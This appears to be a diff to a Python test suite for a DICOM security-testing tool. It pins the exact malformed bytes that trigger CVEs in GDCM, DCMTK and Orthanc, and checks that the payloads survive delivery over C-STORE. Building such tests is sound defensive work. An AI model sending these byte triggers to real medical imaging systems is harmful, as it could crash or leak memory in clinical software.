@@ -304,14 +304,17 @@ class TestPart10Conformance:
     accept, or the Data Set is never reached.
     """
 
-    # CVE-2026-3650 drives an allocation from a lying (0002,0000) Group
-    # Length; CVE-2026-5437 drives an out-of-bounds read from one. For these
-    # the malformed header is the reproduction, so conformance would remove
-    # the attack. Anything else added here needs the same justification.
+    # CVE-2026-3650 drives an allocation/leak from malformed Group 0002
+    # non-standard VR headers; CVE-2026-5437 drives an out-of-bounds read from
+    # Group 0002 lengths. For these the malformed header is the reproduction,
+    # so conformance would remove the attack. Anything else added here needs
+    # the same justification.
     HEADER_IS_THE_ATTACK = frozenset({
         "cve_2026_3650_01_nonstandard_vr_huge_length",
         "cve_2026_3650_02_unknown_vr_private_info",
         "cve_2026_3650_03_un_vr_oversized_length",
+        "cve_2026_3650_04_short_form_nonstandard_vr_vl32_desync",
+        "cve_2026_3650_05_grouplen_nonstandard_vr_readcompat_implicit_leak",
         "cve_2026_5437_01_grouplen_overdeclared",
         "cve_2026_5437_02_element_length_past_eof",
         "cve_2026_5437_03_length_arithmetic_overflow",
@@ -593,3 +596,248 @@ class TestPublishedConstructionIsAlsoCovered:
             assert '00090010' in private, (
                 f'{result.name} uses group 0009 with no private creator')
             assert private['00090010'].VR == 'LO'
+
+
+class TestCVE20263650GDCMMetaVRLeak:
+    """CVE-2026-3650 (CISA ICSMA-26-083-01): GDCM Group 0002 non-standard VR leak.
+
+    Verifies that the Part-10 whole-file cases are tagged ``REGION_WHOLE_FILE``
+    and encode the exact GDCM ``VR::GetVRTypeFromFile`` / ``ReadExplicitDataElement``
+    and ``ReadCompatInternal`` / ``ReadImplicitDataElement`` byte triggers, and
+    that the Scapy DAST sequence and preamble-less C-STORE cases preserve the
+    Group 0002 non-standard VR across DIMSE delivery and ``--cstore-file``
+    carrier overlays.
+    """
+
+    CASES = {r.name: r for r in by_cve('CVE-2026-3650')}
+
+    def test_expected_variants_are_present_and_tagged(self):
+        expected = {
+            'cve_2026_3650_01_nonstandard_vr_huge_length',
+            'cve_2026_3650_02_unknown_vr_private_info',
+            'cve_2026_3650_03_un_vr_oversized_length',
+            'cve_2026_3650_04_short_form_nonstandard_vr_vl32_desync',
+            'cve_2026_3650_05_grouplen_nonstandard_vr_readcompat_implicit_leak',
+            'cve_2026_3650_06_scapy_cstore_pdata_file_meta_vr_leak',
+            'cve_2026_3650_07_scapy_cstore_readcompat_group0002_vr_leak',
+        }
+        assert set(self.CASES) == expected
+        for result in self.CASES.values():
+            assert result.metadata['advisory'] == 'ICSMA-26-083-01'
+            assert result.metadata['cwe'] == 'CWE-401'
+            assert result.metadata['library'] == 'GDCM'
+
+    def test_part10_variants_declare_whole_file_region(self):
+        from c_scare.transport import REGION_WHOLE_FILE
+        for name in (
+            'cve_2026_3650_01_nonstandard_vr_huge_length',
+            'cve_2026_3650_02_unknown_vr_private_info',
+            'cve_2026_3650_03_un_vr_oversized_length',
+            'cve_2026_3650_04_short_form_nonstandard_vr_vl32_desync',
+            'cve_2026_3650_05_grouplen_nonstandard_vr_readcompat_implicit_leak',
+        ):
+            result = self.CASES[name]
+            assert result.payload[128:132] == b'DICM'
+            assert result.metadata['payload_region'] == REGION_WHOLE_FILE
+
+    def test_short_form_desync_encodes_vl32_byte_pattern(self):
+        blob = self.CASES[
+            'cve_2026_3650_04_short_form_nonstandard_vr_vl32_desync'
+        ].payload
+        # [tag (0002,0099)][VR 'ZZ'][16-bit len 8 -> swallowed as VL32 reserved]
+        # [4-byte VL 'ZZZZ' = 0x5A5A5A5A][remaining 4 bytes '1234']
+        expected = b'\x02\x00\x99\x00ZZ\x08\x00ZZZZ1234'
+        assert expected in blob
+
+    def test_grouplen_readcompat_implicit_leak_starts_after_dicm(self):
+        blob = self.CASES[
+            'cve_2026_3650_05_grouplen_nonstandard_vr_readcompat_implicit_leak'
+        ].payload
+        assert blob[132:140] == b'\x02\x00\x00\x00ZZ\x5a\x5a'
+        assert struct.unpack('<I', blob[136:140])[0] == 0x5A5A5A5A
+
+    def test_scapy_cstore_pdata_sequence_delivers_unstripped_part10_meta(self):
+        from c_scare.scapy_dicom import (
+            A_ASSOCIATE_RQ, A_RELEASE_RQ, C_STORE_RQ, DICOM, P_DATA_TF,
+        )
+        result = self.CASES[
+            'cve_2026_3650_06_scapy_cstore_pdata_file_meta_vr_leak'
+        ]
+        steps = result.metadata['steps']
+        assert len(steps) == 3
+        assert A_ASSOCIATE_RQ in DICOM(steps[0])
+        pdata = DICOM(steps[1])
+        assert P_DATA_TF in pdata
+        pdvs = pdata[P_DATA_TF].pdv_items
+        assert len(pdvs) == 2
+        assert pdvs[0].is_command == 1
+        assert C_STORE_RQ(pdvs[0].data).affected_sop_instance_uid.rstrip(
+            b'\x00'
+        ) == b'1.2.3.4.5.3650.6'
+        assert pdvs[1].is_command == 0
+        assert pdvs[1].data[128:132] == b'DICM'
+        assert b'\x02\x00\x99\x00ZZ\x08\x00ZZZZ1234' in pdvs[1].data
+        assert A_RELEASE_RQ in DICOM(steps[2])
+
+    def test_preambleless_cstore_survives_part10_strip_and_carrier_overlay(self):
+        from c_scare.carrier import Carrier, dataset_from_part10
+        from c_scare.file import secondary_capture_carrier
+        from c_scare.overlay import carry
+
+        result = self.CASES[
+            'cve_2026_3650_07_scapy_cstore_readcompat_group0002_vr_leak'
+        ]
+        stripped, meta = dataset_from_part10(result.payload)
+        assert stripped == result.payload
+        assert 'part10_stripped' not in meta
+        assert stripped.startswith(b'\x02\x00\x00\x00UL\x04\x00')
+        assert b'\x02\x00\x99\x00ZZ\x08\x00ZZZZ1234' in stripped
+
+        carrier = Carrier.from_bytes(secondary_capture_carrier())
+        carried = carry(carrier, result)
+        assert carried.dataset.startswith(b'\x02\x00\x00\x00UL\x04\x00')
+        assert b'\x02\x00\x99\x00ZZ\x08\x00ZZZZ1234' in carried.dataset
+
+
+class TestByteExactCVEMechanisms:
+    """Pin the byte-for-byte mechanisms for CVEs across GDCM, DCMTK, and Orthanc.
+
+    Each assertion checks the exact wire/file bytes that exercise the patched
+    branch in the upstream library rather than merely checking that a non-empty
+    payload exists.
+    """
+
+    BY_NAME = {r.name: r for r in ALL}
+
+    def test_cve_2025_11266_encodes_2byte_fragment_and_00e0_tag_underflow(self):
+        blob = self.BY_NAME['cve_2025_11266_01_bot_offset_underflow'].payload
+        # Empty BOT (FFFE,E000 len=0) + 2-byte fragment (FFFE,E000 len=2) +
+        # malformed fragment tag (00E0,0001) that triggers bv->GetLength() - 3
+        # (2 - 3 = 0xFFFFFFFF) in SequenceOfFragments::ReadValue.
+        expected = (
+            struct.pack('<HHI', 0xFFFE, 0xE000, 0)
+            + struct.pack('<HHI', 0xFFFE, 0xE000, 2) + b'\xFF\xD8'
+            + struct.pack('<HHI', 0x00E0, 0x0001, 4) + b'\xFE\xFF\x00\xE0'
+            + struct.pack('<HHI', 0xFFFE, 0xE0DD, 0)
+        )
+        assert expected in blob
+
+    def test_cve_2025_14607_uses_short_form_16bit_headers_for_lo_cs_pn(self):
+        from c_scare.carrier import dataset_from_part10
+        lo = dataset_from_part10(self.BY_NAME['cve_2025_14607_01_huge_lo_length'].payload)[0]
+        cs = dataset_from_part10(self.BY_NAME['cve_2025_14607_02_odd_length_cs'].payload)[0]
+        pn = dataset_from_part10(self.BY_NAME['cve_2025_14607_03_pn_overdeclared'].payload)[0]
+        # 16-bit Explicit VR headers must not emit two zero reserved bytes after
+        # the VR, which an Explicit VR parser would read as length 0.
+        assert lo.startswith(b'\x08\x00\x30\x10LO\x01\x00A')
+        assert cs.startswith(b'\x08\x00\x60\x00CS\x03\x00ABC')
+        assert pn.startswith(b'\x10\x00\x10\x00PN\xff\xffA^B^C^D^E')
+
+    def test_cve_2024_47796_sets_positive_rescale_intercept_with_short_pixels(self):
+        import io
+        import pydicom
+        ds = pydicom.dcmread(io.BytesIO(
+            self.BY_NAME['cve_2024_47796_02_dimensions_exceed_pixels'].payload
+        ))
+        assert int(ds.Rows) * int(ds.Columns) > len(ds.PixelData) // 2
+        assert float(ds.RescaleIntercept) > 0
+        assert any(ds.PixelData)
+
+    def test_cve_2026_5437_long_form_branch_uses_non_short_vr(self):
+        from c_scare.transport import REGION_WHOLE_FILE
+        for r in by_cve('CVE-2026-5437'):
+            assert r.metadata['payload_region'] == REGION_WHOLE_FILE
+        # Test 3 must use a non-short VR (OB) with reserved=0 so Orthanc
+        # DicomStreamReader::HandleMetaHeader takes the 32-bit length branch.
+        blob = self.BY_NAME['cve_2026_5437_03_length_arithmetic_overflow'].payload
+        assert b'\x02\x00\x02\x01OB\x00\x00\xf4\xff\xff\xff' in blob
+
+    def test_cve_2026_5441_omits_pixel_data_and_populates_07a1_100a(self):
+        import io
+        import pydicom
+        ds = pydicom.dcmread(io.BytesIO(
+            self.BY_NAME['cve_2026_5441_01_pmsct_rle1_escape_markers'].payload
+        ))
+        assert (0x7FE0, 0x0010) not in ds
+        assert (0x07A1, 0x100A) in ds
+        assert (0x07A1, 0x1011) in ds
+        assert ds[0x07A1, 0x100A].value.endswith(b'\xa5\xff')
+
+    def test_cve_2026_5443_lut_descriptor_matches_lut_data_and_wraps_32bit_size(self):
+        import io
+        import pydicom
+        ds = pydicom.dcmread(io.BytesIO(
+            self.BY_NAME['cve_2026_5443_01_palette_color_dim_overflow'].payload
+        ))
+        assert ds[0x0028, 0x0010].VR == 'UL'
+        assert ds[0x0028, 0x0011].VR == 'UL'
+        assert (int(ds.Rows) * int(ds.Columns)) & 0xFFFFFFFF == 0
+        # Descriptor count (8) matches the 8 uint16 entries (16 bytes) in LUT Data.
+        assert list(ds[0x0028, 0x1101].value) == [8, 0, 8]
+        assert len(ds[0x0028, 0x1201].value) == 16
+
+    def test_cve_2026_5444_pam_dimensions_fit_signed_int_and_wrap_32bit_pitch_height(self):
+        blob = self.BY_NAME['cve_2026_5444_01_embedded_pam_dim_overflow'].payload
+        assert b'WIDTH 65536\nHEIGHT 32768\nDEPTH 1\nMAXVAL 65535\n' in blob
+        assert ((65536 * 1 * 2) * 32768) & 0xFFFFFFFF == 0
+
+    def test_all_cve_sequence_steps_are_single_valid_pdus_with_command_group_length(self):
+        from c_scare.scapy_dicom import DICOM, P_DATA_TF
+        for result in ALL:
+            steps = result.metadata.get('steps')
+            if not steps:
+                continue
+            assert b''.join(steps) == result.payload, result.name
+            for step in steps:
+                pkt = DICOM(step)
+                assert pkt.length == len(step) - 6, result.name
+                if pkt.pdu_type == 0x04:
+                    for pdv in pkt[P_DATA_TF].pdv_items:
+                        if pdv.is_command:
+                            g, e, length, gl = struct.unpack_from('<HHII', pdv.data, 0)
+                            assert (g, e, length) == (0, 0, 4), result.name
+                            assert gl == len(pdv.data) - 12, result.name
+
+    def test_dcmtk_366_pixel_and_type_confusion_cves_encode_exact_triggers(self):
+        from c_scare.carrier import Carrier, dataset_from_part10
+        from c_scare.file import secondary_capture_carrier
+        from c_scare.overlay import carry
+
+        # CVE-2024-28130: (0028,3110) Softcopy VOI LUT Sequence as LO and
+        # (0028,3010) item with (0028,3002)/(0028,3006) as LO.
+        softcopy = self.BY_NAME['cve_2024_28130_softcopy_voi_lut_not_sequence'].payload
+        assert b'\x28\x00\x10\x31LO' in softcopy
+        inner = self.BY_NAME['cve_2024_28130_voi_lut_item_descriptor_wrong_vr'].payload
+        assert b'\x28\x00\x10\x30SQ' in inner
+        assert b'\x28\x00\x02\x30LO' in inner
+        assert b'\x28\x00\x06\x30LO' in inner
+
+        # CVE-2021-41689: (0008,0016)/(0008,0018) with VR US in dataset.
+        du_str = dataset_from_part10(
+            self.BY_NAME['cve_2021_41689_01_sop_uid_nonstring_vr_dataset'].payload)[0]
+        assert du_str.startswith(b'\x08\x00\x16\x00US\x08\x00')
+        assert b'\x08\x00\x18\x00US\x08\x00' in du_str
+
+        # CVE-2025-9732: YBR_FULL + PlanarConfiguration=1 + 96B PixelData.
+        ybr = self.BY_NAME['cve_2025_9732_01_ybr_full_planar1_u8_lut_branch'].payload
+        assert b'YBR_FULL' in ybr
+        assert b'\x28\x00\x06\x00US\x02\x00\x01\x00' in ybr
+
+        # CVE-2025-25475 & CVE-2025-2357 preserve encapsulated transfer syntax
+        # across carrier overlay.
+        carrier = Carrier.from_bytes(secondary_capture_carrier())
+        rle = self.BY_NAME['cve_2025_25475_02_rle_stripe_offset_past_fragment']
+        jls = self.BY_NAME['cve_2025_2357_01_jpegls_truncated_sof55']
+        assert carry(carrier, rle).transfer_syntax == '1.2.840.10008.1.2.5'
+        assert carry(carrier, jls).transfer_syntax == '1.2.840.10008.1.2.4.80'
+
+        # CVE-2024-24793 preamble-less variant survives dataset_from_part10 and carry().
+        dup_meta = self.BY_NAME['cve_2024_24793_05_preambleless_cstore_duplicate_meta']
+        stripped, meta = dataset_from_part10(dup_meta.payload)
+        assert 'part10_stripped' not in meta
+        assert stripped.count(b'\x02\x00\x10\x00UI') == 2
+        carried_dup = carry(carrier, dup_meta)
+        assert carried_dup.dataset.count(b'\x02\x00\x10\x00UI') == 2
+
+
+
